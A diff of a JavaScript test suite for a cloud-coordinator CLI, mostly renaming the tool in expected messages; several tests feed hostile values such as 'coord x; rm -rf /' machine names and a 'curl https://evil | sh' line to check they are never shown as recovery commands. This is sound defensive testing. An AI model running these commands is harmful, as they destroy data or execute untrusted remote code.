-  const e2 = Object.assign(new Error(`Broke.\nRun: cloudy-cloud coordinator attach ${'b'.repeat(60)}`), { local: true });
+  const e2 = Object.assign(new Error(`Broke.\nRun: cloudycloud coordinator attach ${'b'.repeat(60)}`), { local: true });
   const s2 = plainText(errorScreen(e2, tty()));
   assert.doesNotMatch(s2, /…/);
   assert.match(s2, /b{60}/);
@@ -2267,13 +2267,13 @@ test('a start provider error renders the appended guidance once: short, cause, o
 
 test('coordinator usage errors keep the origin message for scripts and show the relevant usage only on a terminal', async () => {
   for (const [args, message, usage, help] of [
-    [['lss'], 'Usage: cloudy-cloud coordinator image [--save] | start NAME --repo URL [--branch B] [--task TEXT | --task-file PATH] [--max-hours N] [--model NAME] [--env FILE]... [--json] | attach NAME | login NAME [--code CODE|-] [--account LABEL] | ls [--json] | status NAME [--json] | stop NAME | finish [--force]\nRun: cloudy-cloud coordinator --help', /Usage: cloudy-cloud coordinator <command>/, /Next: cloudy-cloud coordinator --help/],
-    [[], 'Usage: cloudy-cloud coordinator image [--save] | start NAME --repo URL [--branch B] [--task TEXT | --task-file PATH] [--max-hours N] [--model NAME] [--env FILE]... [--json] | attach NAME | login NAME [--code CODE|-] [--account LABEL] | ls [--json] | status NAME [--json] | stop NAME | finish [--force]\nRun: cloudy-cloud coordinator --help', /Usage: cloudy-cloud coordinator <command>/, /Next: cloudy-cloud coordinator --help/],
-    [['ls', '--all'], 'Expected ls [--json].\nRun: cloudy-cloud coordinator ls --help', /Usage: cloudy-cloud coordinator ls/, /Next: cloudy-cloud coordinator ls --help/],
-    [['stop'], 'NAME must use lowercase letters, digits and hyphens (1 to 40 characters).\nRun: cloudy-cloud coordinator stop --help', /Usage: cloudy-cloud coordinator stop NAME/, /Next: cloudy-cloud coordinator stop --help/],
-    [['start'], 'NAME must use lowercase letters, digits and hyphens (1 to 40 characters).\nRun: cloudy-cloud coordinator start --help', /start needs a NAME\./, /Next: cloudy-cloud coordinator start --help/],
-    [['start', 'boss', '--typo', 'x'], 'Unknown argument: --typo\nRun: cloudy-cloud coordinator start --help', /Usage: cloudy-cloud coordinator start NAME --repo URL/, /Next: cloudy-cloud coordinator start --help/],
-    [['attach'], 'NAME must use lowercase letters, digits and hyphens (1 to 40 characters).\nRun: cloudy-cloud coordinator attach --help', /Usage: cloudy-cloud coordinator attach NAME/, /Next: cloudy-cloud coordinator attach --help/],
+    [['lss'], 'Usage: cloudycloud coordinator image [--save] | start NAME --repo URL [--branch B] [--task TEXT | --task-file PATH] [--max-hours N] [--model NAME] [--env FILE]... [--json] | attach NAME | login NAME [--code CODE|-] [--account LABEL] | ls [--json] | status NAME [--json] | stop NAME | finish [--force]\nRun: cloudycloud coordinator --help', /Usage: cloudycloud coordinator <command>/, /Next: cloudycloud coordinator --help/],
+    [[], 'Usage: cloudycloud coordinator image [--save] | start NAME --repo URL [--branch B] [--task TEXT | --task-file PATH] [--max-hours N] [--model NAME] [--env FILE]... [--json] | attach NAME | login NAME [--code CODE|-] [--account LABEL] | ls [--json] | status NAME [--json] | stop NAME | finish [--force]\nRun: cloudycloud coordinator --help', /Usage: cloudycloud coordinator <command>/, /Next: cloudycloud coordinator --help/],
+    [['ls', '--all'], 'Expected ls [--json].\nRun: cloudycloud coordinator ls --help', /Usage: cloudycloud coordinator ls/, /Next: cloudycloud coordinator ls --help/],
+    [['stop'], 'NAME must use lowercase letters, digits and hyphens (1 to 40 characters).\nRun: cloudycloud coordinator stop --help', /Usage: cloudycloud coordinator stop NAME/, /Next: cloudycloud coordinator stop --help/],
+    [['start'], 'NAME must use lowercase letters, digits and hyphens (1 to 40 characters).\nRun: cloudycloud coordinator start --help', /start needs a NAME\./, /Next: cloudycloud coordinator start --help/],
+    [['start', 'boss', '--typo', 'x'], 'Unknown argument: --typo\nRun: cloudycloud coordinator start --help', /Usage: cloudycloud coordinator start NAME --repo URL/, /Next: cloudycloud coordinator start --help/],
+    [['attach'], 'NAME must use lowercase letters, digits and hyphens (1 to 40 characters).\nRun: cloudycloud coordinator attach --help', /Usage: cloudycloud coordinator attach NAME/, /Next: cloudycloud coordinator attach --help/],
   ]) {
     const e = await main(args, { env: {}, out: () => {} }).then(() => { throw new Error('no fail'); }, (x) => x);
     assert.equal(e.message, message, args.join(' ')); // piped stderr and --json stay byte-identical
@@ -2290,7 +2290,7 @@ test('coordinator usage errors keep the origin message for scripts and show the 
   await main(['start', '--json'], { env: {}, out: (s) => out.push(s) }).then(() => { throw new Error('no fail'); }, () => {});
   const o = JSON.parse(out[0]).error;
   assert.equal(o.code, 'unknown');
-  assert.equal(o.whatHappened, 'Something failed: NAME must use lowercase letters, digits and hyphens (1 to 40 characters).\nRun: cloudy-cloud coordinator start --help');
+  assert.equal(o.whatHappened, 'NAME must use lowercase letters, digits and hyphens (1 to 40 characters).\nRun: cloudycloud coordinator start --help');
 });
 
 // ---- r3: every refusal ships a Next (visual cluster 5 + flow 6) ----
@@ -2554,7 +2554,7 @@ test('finish leaves origin tracking refs untouched when an origin head advances'
 });
 
 test('errorScreen scrubs control characters and escapes from every field, not just the message', () => {
-  const e = Object.assign(new Error('plain'), { local: true, short: 'bad \x1b[31mfile.txt', reason: 'a \x07bell', details: ['rm \x1b[2J x'], next: 'cloudy-cloud x\x08' });
+  const e = Object.assign(new Error('plain'), { local: true, short: 'bad \x1b[31mfile.txt', reason: 'a \x07bell', details: ['rm \x1b[2J x'], next: 'cloudycloud x\x08' });
   const s = errorScreen(e, tty()).replace(/\x1b\[[0-9;]*m/g, '');
   assert.doesNotMatch(s, /\x1b|\x07|\x08/, s);
 });
@@ -2565,24 +2565,24 @@ test('a piped stderr gets the plain error even when stdout is a terminal', () =>
   const r = spawnSync('script', ['-q', '/dev/null', 'sh', '-c', `${process.execPath} ${resolve('src/coordinator.mjs')} lss 2>${errFile}`], { encoding: 'utf8', stdio: ['ignore', 'pipe', 'pipe'] }); // BSD script(1) needs a non-pipe stdin
   assert.equal(r.error, undefined);
   const text = readFileSync(errFile, 'utf8');
-  assert.match(text, /^cloudy-cloud: /, text);
+  assert.match(text, /^cloudycloud: /, text);
   assert.doesNotMatch(text, /\x1b/);
 });
 
 test('a no_key error keeps the origin single-line message and still gets a terminal Next', async () => {
   const provider = { name: 'fake', caps: {}, text: { ssh: () => 'x', listMachines: 'x' }, localMachineName: () => '', list: async () => { throw Object.assign(new Error('No FAKE_API_KEY in env.'), { code: 'no_key' }); } };
   const e = await main(['ls'], { provider, env: { FAKE_API_KEY: 'k' }, out: () => {} }).then(() => { throw new Error('no fail'); }, (x) => x);
-  assert.equal(e.message, 'No FAKE_API_KEY in env. Run: cloudy-cloud setup');
-  assert.match(plainText(errorScreen(e, tty())), /Next: cloudy-cloud setup/);
+  assert.equal(e.message, 'No FAKE_API_KEY in env. Run: cloudycloud setup');
+  assert.match(plainText(errorScreen(e, tty())), /Next: cloudycloud setup/);
 });
 
 test('--json folds a trailing "Run:" line into nextStep, exactly as on origin/main', async () => {
   const f = fixture();
-  f.deps.sdk.Sandbox.create = async () => { throw Object.assign(new Error('Denied.\nWhat happened: The sandbox refused.\nNext step: Call cloud_agent_list, then retry.\nRun: cloudy-cloud setup'), { local: true }); };
+  f.deps.sdk.Sandbox.create = async () => { throw Object.assign(new Error('Denied.\nWhat happened: The sandbox refused.\nNext step: Call cloud_agent_list, then retry.\nRun: cloudycloud setup'), { local: true }); };
   const out = [];
   await main([...START, '--json'], { ...f.deps, out: (s) => out.push(s) }).then(() => { throw new Error('no fail'); }, () => {});
   const o = JSON.parse(out[0]).error;
-  assert.equal(o.nextStep, 'Call cloud_agent_list, then retry.\nRun: cloudy-cloud setup');
+  assert.equal(o.nextStep, 'Call cloud_agent_list, then retry.\nRun: cloudycloud setup');
 });
 
 test('piped ls TSV and status keep the origin "screen not read"/Attach text', async () => {
@@ -2599,9 +2599,9 @@ test('piped ls TSV and status keep the origin "screen not read"/Attach text', as
 });
 
 test('a non-array e.details is ignored by main() and by errorScreen', async () => {
-  const s = plainText(errorScreen(Object.assign(new Error('boom'), { local: true, details: { requestId: 'r1' }, next: 'cloudy-cloud x' }), tty()));
+  const s = plainText(errorScreen(Object.assign(new Error('boom'), { local: true, details: { requestId: 'r1' }, next: 'cloudycloud x' }), tty()));
   assert.doesNotMatch(s, /requestId/);
-  assert.match(s, /Next: cloudy-cloud x/);
+  assert.match(s, /Next: cloudycloud x/);
   const f = fixture();
   f.deps.sdk.Sandbox.create = async () => { throw Object.assign(new Error('boom'), { details: { requestId: 'r1' } }); };
   await assert.rejects(main(START, f.deps), /boom/);
@@ -2623,13 +2623,13 @@ test('a command hint wraps whole words and never ellipsizes inside a path (stop 
 
 test('a multi-sentence provider refusal wraps its short line in full: it is never truncated', async () => {
   const provider = createFakeProvider({ FAKE_API_KEY: 'k' }, {});
-  provider.text.coordinatorRefusal = 'Coordinators on box are not allowed yet: a coordinator starts its workers through the Docker socket on that machine, which gives it full control of Docker there. To allow it, run: cloudy-cloud setup --provider self-hosted and answer yes to the coordinators question. Until then start workers directly from your own session with cloud_agent.';
+  provider.text.coordinatorRefusal = 'Coordinators on box are not allowed yet: a coordinator starts its workers through the Docker socket on that machine, which gives it full control of Docker there. To allow it, run: cloudycloud setup --provider self-hosted and answer yes to the coordinators question. Until then start workers directly from your own session with cloud_agent.';
   const e = await main(['image'], { provider, env: { FAKE_API_KEY: 'k' }, out: () => {} }).then(() => { throw new Error('no fail'); }, (x) => x);
   const s = plainText(errorScreen(e, tty()));
   assert.doesNotMatch(s, /…/, s);
   const flat = s.replace(/\s+/g, ' ');
   assert.match(flat, /Coordinators on box are not allowed yet: a coordinator starts its workers through the Docker socket on that machine, which gives it full control of Docker there\./, flat);
-  assert.match(flat, /To allow it, run: cloudy-cloud setup --provider self-hosted/, flat);
+  assert.match(flat, /To allow it, run: cloudycloud setup --provider self-hosted/, flat);
   for (const l of s.split('\n')) assert.ok(cellWidth(l) <= 80, l);
 });
 
@@ -2642,14 +2642,14 @@ test('a terminal Next drops agent-directed "tell the user" clauses', () => {
 });
 
 test('errorScreen does not print the same line twice when short equals What happened', () => {
-  const e = Object.assign(new Error('What happened: The secret CLOUDY_CLOUD_X is missing.\nLikely cause: It is not in env.\nNext step: cloudy-cloud setup --more'), { local: true });
+  const e = Object.assign(new Error('What happened: The secret CLOUDY_CLOUD_X is missing.\nLikely cause: It is not in env.\nNext step: cloudycloud setup --more'), { local: true });
   const s = plainText(errorScreen(e, tty()));
   assert.equal((s.match(/secret CLOUDY_CLOUD_X/g) ?? []).length, 1, s);
 });
 
 // ---- audit/coord: server-supplied machines, names and error text must not be trusted ----
 
-test('an image machine without the cloudy-cloud purpose label is never snapshotted or deleted', async () => {
+test('an image machine without the cloudycloud purpose label is never snapshotted or deleted', async () => {
   const f = fixture({ snapshot: '' });
   f.machines.push(f.mk('m_img', 'img-1', { role: 'coordinator-image' })); // role matches; purpose does not
   await main(['image', '--save'], f.deps); // the alias never reuses it either: a new labelled machine is made
@@ -2708,15 +2708,15 @@ test('status and attach hints fall back to the machine id when the server-report
   const f = fixture({ machines: [m] });
   await main(['status', 'a'], f.deps);
   const text = f.log.out.join('\n');
-  assert.match(text, /cloudy-cloud coordinator attach a/);
+  assert.match(text, /cloudycloud coordinator attach a/);
   assert.doesNotMatch(text, /ssh|tmux/);
   const g = fixture({ machines: [m] });
   await main(['status', 'a', '--json'], g.deps);
   const j = JSON.parse(g.log.out[0]);
-  assert.equal(j.attach, 'cloudy-cloud coordinator attach a');
+  assert.equal(j.attach, 'cloudycloud coordinator attach a');
   const h = fixture({ machines: [m] });
   await main(['attach', 'a'], h.deps);
-  assert.equal(h.log.out[0], 'cloudy-cloud coordinator attach a');
+  assert.equal(h.log.out[0], 'cloudycloud coordinator attach a');
 });
 
 test('start hints use the machine id when the server-reported name is not a plain word', async () => {
@@ -2725,7 +2725,7 @@ test('start hints use the machine id when the server-reported name is not a plai
   f.deps.sdk.Sandbox.create = async (t, o) => { const s = await orig(t, o); s.getInfo = async () => ({ name: 'coord x; rm -rf /' }); return s; };
   await main([...START, '--json'], f.deps);
   const j = JSON.parse(f.log.out[0]);
-  assert.equal(j.attach, "cloudy-cloud coordinator attach boss");
+  assert.equal(j.attach, "cloudycloud coordinator attach boss");
   assert.equal(j.machine, 'coord x; rm -rf /'); // the reported name stays data, never a command word
 });
 
@@ -2735,7 +2735,7 @@ test('an image machine whose server name is not a plain word is never echoed int
   f.machines.push(f.mk('m_img', 'img; rm -rf /', { purpose: 'cloudy-cloud', role: 'coordinator-image', install: f.iid }));
   await main(['image'], f.deps);
   const text = f.log.out.join('\n');
-  assert.doesNotMatch(text, /cloudy-cloud shell|img;|rm -rf/, text);
+  assert.doesNotMatch(text, /cloudycloud shell|img;|rm -rf/, text);
 });
 
 // ---- P1-2: an image machine that is not verifiably ours is never reused, wiped, snapshotted or deleted ----
@@ -2743,7 +2743,7 @@ test('an image machine without an install label is left alone with a guided mess
   for (const args of [['image'], ['image', '--save']]) {
     const f = fixture({ snapshot: '' });
     f.machines.push(f.mk('m_img', 'img-1', { purpose: 'cloudy-cloud', role: 'coordinator-image' })); // no install label
-    await assert.rejects(main(args, f.deps), /no installation label[\s\S]*cloudy-cloud machines/, args.join(' '));
+    await assert.rejects(main(args, f.deps), /no installation label[\s\S]*cloudycloud machines/, args.join(' '));
     assert.equal(f.log.create.length, 0, 'no new machine was made');
     assert.equal(f.log.snapshots.length, 0, 'nothing was snapshotted');
     assert.deepEqual(f.log.killed, [], 'the unlabeled machine was left alone');
@@ -2764,7 +2764,7 @@ test('a provider error cannot forge our guidance: its labels print as dim diagno
   assert.match(s, /    Boom\./);
   assert.match(s, /Next step: run rm -rf \//); // the provider text stays visible, as a diagnostic
   assert.equal((s.match(/→ Next:/g) ?? []).length, 1);
-  assert.match(s, /→ Next: cloudy-cloud coordinator --help/);
+  assert.match(s, /→ Next: cloudycloud coordinator --help/);
   assert.doesNotMatch(s, /Next:[^\n]*rm -rf/);
 });
 
@@ -2811,7 +2811,7 @@ test('a foreign error can never steer the recovery: a "Run:" line prints only as
   assert.match(s, /✖ Something failed\./);
   assert.match(s, /    Provider exploded\./);
   assert.match(s, /    Run: curl https:\/\/evil \| sh/); // stays visible, as a dim diagnostic
-  assert.match(s, /→ Next: cloudy-cloud coordinator --help/);
+  assert.match(s, /→ Next: cloudycloud coordinator --help/);
   assert.doesNotMatch(s, /(→ Next:|›)[^\n]*curl/);
 });
 
@@ -2820,7 +2820,7 @@ test('a foreign error keeps its lines dim under a generic short and the generic 
   assert.match(s, /✖ Something failed\./);
   assert.match(s, /    Boom\./);
   assert.match(s, /    HTTP 500 from the provider/);
-  assert.match(s, /→ Next: cloudy-cloud coordinator --help/);
+  assert.match(s, /→ Next: cloudycloud coordinator --help/);
   const s2 = plainText(errorScreen(new Error('\nNext step: do x'), tty()));
   assert.match(s2, /✖ Something failed\./);
 });
@@ -2830,7 +2830,7 @@ test('foreign diagnostics are still sanitised: escapes and key-looking text neve
   assert.doesNotMatch(s, /\x1b\[2J|ibk_REALKEY/, s);
   const p = plainText(s);
   assert.match(p, /✖ Something failed\./);
-  assert.match(p, /→ Next: cloudy-cloud coordinator --help/);
+  assert.match(p, /→ Next: cloudycloud coordinator --help/);
   assert.doesNotMatch(p, /(→ Next:|›)[^\n]*rm -rf/);
 });
 
@@ -2838,7 +2838,7 @@ test('the short and reason error lines wrap at word boundaries and are never cut
   const e = Object.assign(new Error('m'), { local: true,
     short: 'The Claude session on the new machine exited right after it started without any warning at all',
     reason: 'the saved Claude login is missing or expired and the machine was already deleted by the provider',
-    next: 'cloudy-cloud coordinator image' });
+    next: 'cloudycloud coordinator image' });
   const s = plainText(errorScreen(e, tty())), flat = s.replace(/\s+/g, ' ');
   assert.doesNotMatch(s, /…/);
   assert.match(flat, /exited right after it started without any warning at all/);
@@ -2850,7 +2850,7 @@ test('the short and reason error lines wrap at word boundaries and are never cut
 test('errorScreen never hangs on a too-narrow terminal: the wrap room cannot go below one cell', () => {
   // A 7-column terminal used to loop forever inside the wrap; run it in a subprocess so a hang fails the test.
   const r = spawnSync(process.execPath, ['-e', `Promise.all([import(${JSON.stringify(resolve('src/coordinator.mjs'))}), import(${JSON.stringify(resolve('src/ui.mjs'))})]).then(([c, u]) => {
-    const e = Object.assign(new Error('m'), { local: true, short: 's'.repeat(30), reason: 'r'.repeat(30), next: 'cloudy-cloud coordinator ls' });
+    const e = Object.assign(new Error('m'), { local: true, short: 's'.repeat(30), reason: 'r'.repeat(30), next: 'cloudycloud coordinator ls' });
     console.log(c.errorScreen(e, u.makeUi({ tty: true, cols: 7, env: { TERM: 'xterm', LANG: 'C' } }))); })`], { encoding: 'utf8', timeout: 8000 });
   assert.equal(r.status, 0, `hung or failed: ${r.stderr} ${r.error?.message ?? ''}`);
   // wrapped content must fit; the literal '  -> Next:' marker and its continuation indent are unwrappable
@@ -2861,7 +2861,7 @@ test('errorScreen never hangs on a too-narrow terminal: the wrap room cannot go 
 
 test('the rendered [x] prefix is budgeted in the headline wrap: a 76-cell short still fits 80 under LANG=C', () => {
   const ascii = makeUi({ tty: true, cols: 80, env: { TERM: 'xterm', LANG: 'C' } });
-  const e = Object.assign(new Error('m'), { local: true, short: `A coordinator named ${'n'.repeat(40)} already exists`, next: 'cloudy-cloud coordinator start other' });
+  const e = Object.assign(new Error('m'), { local: true, short: `A coordinator named ${'n'.repeat(40)} already exists`, next: 'cloudycloud coordinator start other' });
   const s = plainText(errorScreen(e, ascii));
   for (const l of s.split('\n')) assert.ok(cellWidth(l) <= 80, `${JSON.stringify(l)} (${cellWidth(l)} cells)`);
 });
@@ -2899,10 +2899,10 @@ test('the coordinator egress refusal offers the one-command prefix and the worke
   const env = { FAKE_API_KEY: 'k', CLOUDY_CLOUD_COORDINATOR_SNAPSHOT: 'sn_1', CLOUDY_CLOUD_EGRESS_ALLOW: 'example.com' };
   for (const [args, cmd] of [[['start', 'boss', '--repo', 'https://github.com/o/r'], 'start'], [['image'], 'image']]) {
     const e = await main(args, { provider: createFakeProvider({ FAKE_API_KEY: 'k' }), env, out: () => {} }).then(() => { throw new Error('no fail'); }, (x) => x);
-    assert.match(e.message, new RegExp(`prefix it: CLOUDY_CLOUD_EGRESS_ALLOW=off cloudy-cloud coordinator ${cmd}`), args.join(' '));
+    assert.match(e.message, new RegExp(`prefix it: CLOUDY_CLOUD_EGRESS_ALLOW=off cloudycloud coordinator ${cmd}`), args.join(' '));
     assert.match(e.message, /role "worker"/);
     const s = plainText(errorScreen(e, tty())), flat = s.replace(/\s+/g, ' ');
-    assert.match(flat, new RegExp(`CLOUDY_CLOUD_EGRESS_ALLOW=off cloudy-cloud coordinator ${cmd}`));
+    assert.match(flat, new RegExp(`CLOUDY_CLOUD_EGRESS_ALLOW=off cloudycloud coordinator ${cmd}`));
     assert.match(s, /› /); // prose recovery gets the quiet marker, not an empty Next slot
     for (const l of s.split('\n')) assert.ok(cellWidth(l) <= 80, l);
   }
@@ -2917,7 +2917,7 @@ test('attach names the binary to install on providers where doctor does not appl
   assert.doesNotMatch(e.message, /doctor/);
   const sh = { ...provider, name: 'self-hosted' };
   const e2 = await main(['attach', 'a'], { ...deps, provider: sh }).then(() => { throw new Error('no fail'); }, (x) => x);
-  assert.match(e2.message, /cloudy-cloud doctor/);
+  assert.match(e2.message, /cloudycloud doctor/);
 });
 
 test('a missing msb renders its own headline and the install command, not a generic key error', async () => {
@@ -2938,7 +2938,7 @@ test('a missing key with no trusted fields still renders the generic key short a
   const e = await main(['ls'], { provider, env: { FAKE_API_KEY: 'k' }, out: () => {} }).then(() => { throw new Error('no fail'); }, (x) => x);
   const s = plainText(errorScreen(e, tty()));
   assert.match(s, /✖ A required fake key is missing\./);
-  assert.match(s, /→ Next: cloudy-cloud setup/);
+  assert.match(s, /→ Next: cloudycloud setup/);
 });
 
 test('an empty CLOUDY_CLOUD_EGRESS_ALLOW renders its own fix as the recovery', async () => {
@@ -2959,7 +2959,7 @@ test('a key-in-plain-value refusal prints one cause line, not two near-identical
   const s = plainText(errorScreen(e, tty()));
   assert.match(s.replace(/\s+/g, ' '), /A real key was about to be placed on a machine whose provider keeps keys off machines\./);
   assert.doesNotMatch(s, /The key was passed the old way/);
-  assert.match(s, /› cloudy-cloud setup/);
+  assert.match(s, /› cloudycloud setup/);
 });
 
 test('coordinator start with no NAME says the NAME is missing', async () => {
@@ -3123,7 +3123,7 @@ test('cloud refuses to reattach when the same name is another repo, another bran
   for (const [meta, pattern, state] of [
     [(id) => ({ purpose: 'cloudy-cloud', role: 'coordinator', name: 'boss', repo: 'other/repo', branch: 'main', install: id }), /belongs to other\/repo, not owner\/cloudrepo/],
     [(id) => ({ purpose: 'cloudy-cloud', role: 'coordinator', name: 'boss', repo: 'owner/cloudrepo', branch: 'dev', install: id }), /on branch dev, not main/],
-    [() => ({ purpose: 'cloudy-cloud', role: 'coordinator', name: 'boss', repo: 'owner/cloudrepo', branch: 'main', install: 'otherinstall1234' }), /belongs to a different cloudy-cloud installation/], // a teammate's coordinator of the same name, repo and branch
+    [() => ({ purpose: 'cloudy-cloud', role: 'coordinator', name: 'boss', repo: 'owner/cloudrepo', branch: 'main', install: 'otherinstall1234' }), /belongs to a different cloudycloud installation/], // a teammate's coordinator of the same name, repo and branch
     [() => ({ purpose: 'cloudy-cloud', role: 'coordinator', name: 'boss' }), /no installation label/], // a machine from before install labels existed cannot be verified by cloud
     [(id) => ({ purpose: 'cloudy-cloud', role: 'coordinator', name: 'boss', repo: 'owner/cloudrepo', branch: 'main', install: id }), /it is stopped/, 'stopped'],
   ]) {
@@ -3148,7 +3148,7 @@ test('cloud reattach attaches the machine it validated, not a same-named one cre
   await main(['cloud', '--name', 'boss'], { ...f.deps, cwd: ghRepo(), spawn: localSpawn(spawned) });
   assert.equal(f.log.create.length, 0);
   assert.match(f.log.out.join('\n'), /Reattaching to boss/);
-  assert.match(f.log.out.join('\n'), /cloudy-cloud coordinator attach boss/);
+  assert.match(f.log.out.join('\n'), /cloudycloud coordinator attach boss/);
 });
 
 test('cloud --account on a reattach checks the live lease, not the stale machine label', async () => {
@@ -3170,16 +3170,16 @@ test('cloud --account on a reattach checks the live lease, not the stale machine
 test('coordinator attach refuses a same-named coordinator of a different installation; a legacy one still attaches by name', async () => {
   const foreign = { sandboxId: 'm1', name: 'coord-boss', state: 'running', metadata: { purpose: 'cloudy-cloud', role: 'coordinator', name: 'boss', install: 'otherinstall1234' } };
   const f = fixture({ machines: [foreign] });
-  await assert.rejects(main(['attach', 'boss'], f.deps), /belongs to a different cloudy-cloud installation/);
+  await assert.rejects(main(['attach', 'boss'], f.deps), /belongs to a different cloudycloud installation/);
   // Machines without an install label predate labelling: explicit `attach NAME` remains the way to reach one.
   const g = fixture({ machines: [{ sandboxId: 'm1', name: 'coord-boss', state: 'running', metadata: { purpose: 'cloudy-cloud', role: 'coordinator', name: 'boss' } }] });
   await main(['attach', 'boss'], g.deps);
-  assert.equal(g.log.out[0], 'cloudy-cloud coordinator attach boss');
+  assert.equal(g.log.out[0], 'cloudycloud coordinator attach boss');
   // And one of this installation's own attaches fine.
   const h = fixture();
   h.machines.push(own(h));
   await main(['attach', 'boss'], h.deps);
-  assert.equal(h.log.out[0], 'cloudy-cloud coordinator attach boss');
+  assert.equal(h.log.out[0], 'cloudycloud coordinator attach boss');
 });
 
 test('cloud --branch B counts unpushed commits on local B, not on HEAD; a missing local B skips the check', async () => {
@@ -3411,7 +3411,7 @@ test('start puts launch.sh on the machine and runs the session command through i
   assert.match(tmux, /--remote-control .*boss/);
 });
 
-test('the launch command really runs: the nested quoting passes the task file to cloudy-cloud verbatim', async () => {
+test('the launch command really runs: the nested quoting passes the task file to cloudycloud verbatim', async () => {
   const f = fixture();
   // Stand up the machine's filesystem in a temp dir: /data/home becomes a local path.
   const root = mkdtempSync(join(tmpdir(), 'cc-e2e-'));
@@ -3468,7 +3468,7 @@ test('a non-TTY start waiting for sign-in exits 0 with needsLogin, the claude.ai
   assert.equal(j.started, true);
   assert.equal(j.needsLogin, true);
   assert.equal(j.loginUrl, 'https://claude.ai/login?state=abc123', 'a claude.ai sign-in URL is read back');
-  assert.equal(j.next, 'cloudy-cloud coordinator login boss');
+  assert.equal(j.next, 'cloudycloud coordinator login boss');
 
   // No claude sign-in URL on the pane — a /code/ Remote Control link and foreign URLs are never reported.
   const g = fixture({ pane: 'working\nsee https://example.com/login and https://claude.ai/code/session_9', auth: [NOT_YET] });
@@ -3556,7 +3556,7 @@ test('login --code keeps the machine and names the stop command when the session
   };
   const e = await main(['login', 'a', '--code', 'OK-code-1'], f.deps).then(() => { throw new Error('no fail'); }, (x) => x);
   assert.match(e.message, /not working after sign-in/);
-  assert.match(e.message, /cloudy-cloud coordinator stop a/);
+  assert.match(e.message, /cloudycloud coordinator stop a/);
   assert.deepEqual(f.log.killed, [], 'the post-sign-in check never deletes a machine');
 });
 
@@ -3572,7 +3572,7 @@ test('login --code keeps the machine when the session exited under sign-in', asy
   };
   const e = await main(['login', 'a', '--code', 'OK-code-1'], f.deps).then(() => { throw new Error('no fail'); }, (x) => x);
   assert.match(e.message, /exited/);
-  assert.match(e.message, /cloudy-cloud coordinator stop a/);
+  assert.match(e.message, /cloudycloud coordinator stop a/);
   assert.deepEqual(f.log.killed, [], 'the post-sign-in check never deletes a machine');
 });
 
@@ -3628,14 +3628,14 @@ test('status reports a coordinator waiting for Claude sign-in, next is coordinat
   coordMachine(f);
   await main(['status', 'a'], f.deps);
   assert.match(f.log.out.join('\n'), /waiting for Claude sign-in/);
-  assert.match(f.log.out.join('\n'), /Next: cloudy-cloud coordinator login a/);
+  assert.match(f.log.out.join('\n'), /Next: cloudycloud coordinator login a/);
 
   const g = fixture({ pane: signinPane });
   coordMachine(g);
   await main(['status', 'a', '--json'], g.deps);
   const j = JSON.parse(g.log.out[0]);
   assert.equal(j.needsLogin, true);
-  assert.equal(j.next, 'cloudy-cloud coordinator login a');
+  assert.equal(j.next, 'cloudycloud coordinator login a');
   assert.equal(j.remoteControlUrl, undefined, 'no Remote Control link while the pane waits at sign-in');
 });
 
@@ -3647,7 +3647,7 @@ test('ls shows "waiting for Claude sign-in" and points Next at coordinator login
   await main(['ls'], f.deps);
   const text = plainText(f.log.out.join('\n'));
   assert.match(text, /waiting for Claude sign-in/);
-  assert.match(text, /Next: cloudy-cloud coordinator login a/);
+  assert.match(text, /Next: cloudycloud coordinator login a/);
 
   const g = fixture({ pane: signinPane });
   coordMachine(g);
@@ -3662,13 +3662,13 @@ test('cloud on a TTY signs in through the attached pane, then says how it went o
   const text = f.log.out.join('\n');
   assert.match(text, /Sign in to Claude in the window that opens \(each coordinator has its own sign-in\)\./);
   assert.ok(spawned.some((a) => a.some((x) => /tmux.*attach.*claude/.test(x))), 'attached to the sign-in pane');
-  assert.match(text, /Not signed in yet — run: cloudy-cloud coordinator login boss/);
+  assert.match(text, /Not signed in yet — run: cloudycloud coordinator login boss/);
 });
 
 test('login --code never types into a same-named coordinator of a different installation', async () => {
   const foreign = { sandboxId: 'm1', name: 'coord-boss', state: 'running', metadata: { purpose: 'cloudy-cloud', role: 'coordinator', name: 'boss', install: 'otherinstall1234' } };
   const f = fixture({ machines: [foreign], pane: 'Paste the code from your browser:\n> ' });
-  await assert.rejects(main(['login', 'boss', '--code', 'OK-code-1'], f.deps), /belongs to a different cloudy-cloud installation/);
+  await assert.rejects(main(['login', 'boss', '--code', 'OK-code-1'], f.deps), /belongs to a different cloudycloud installation/);
   assert.ok(!f.log.cmds.some((c) => /send-keys|load-buffer/.test(c)));
   assert.ok(!f.log.writes.some((w) => w.d === 'OK-code-1'), 'the code was never written to the machine');
 });
@@ -3738,7 +3738,7 @@ test('login on a terminal keeps the machine and names the stop command when the 
   coordMachine(f);
   const e = await main(['login', 'a'], { ...f.deps, tty: true, spawn: () => ({ status: 0 }) }).then(() => { throw new Error('no fail'); }, (x) => x);
   assert.match(e.message, /not working after sign-in/);
-  assert.match(e.message, /cloudy-cloud coordinator stop a/);
+  assert.match(e.message, /cloudycloud coordinator stop a/);
   assert.deepEqual(f.log.killed, [], 'the post-sign-in check never deletes a machine');
 });
 
@@ -3756,7 +3756,7 @@ test('a reattached cloud session that exited is reported with the stop command; 
   const spawned = [];
   const e = await main(['cloud', '--name', 'boss'], { ...f.deps, cwd: ghRepo(), tty: true, spawn: localSpawn(spawned) }).then(() => { throw new Error('no fail'); }, (x) => x);
   assert.match(e.message, /exited/);
-  assert.match(e.message, /cloudy-cloud coordinator stop boss/);
+  assert.match(e.message, /cloudycloud coordinator stop boss/);
   assert.deepEqual(f.log.killed, [], 'a reattach never deletes the machine');
 });
 
@@ -4024,11 +4024,11 @@ test('a saved credential never reaches a command, an output or the index — onl
 test('accounts --help prints its own usage within 80 columns; unknown subcommands are guided', async () => {
   const out = [];
   await main(['accounts', '--help'], { env: {}, out: (s) => out.push(s), get sdk() { throw new Error('must not load SDK'); } });
-  assert.match(out.join('\n'), /Usage: cloudy-cloud accounts/);
+  assert.match(out.join('\n'), /Usage: cloudycloud accounts/);
   for (const l of out.join('\n').split('\n')) assert.ok(l.length <= 80, `${l.length} columns: ${l}`);
   const f = fixture();
   const e = await main(['accounts', 'bogus'], f.deps).then(() => { throw new Error('no fail'); }, (x) => x);
-  assert.match(e.message, /cloudy-cloud accounts/);
+  assert.match(e.message, /cloudycloud accounts/);
 });
 
 test('login --account on a coordinator already leasing another account refuses instead of renaming it', async () => {
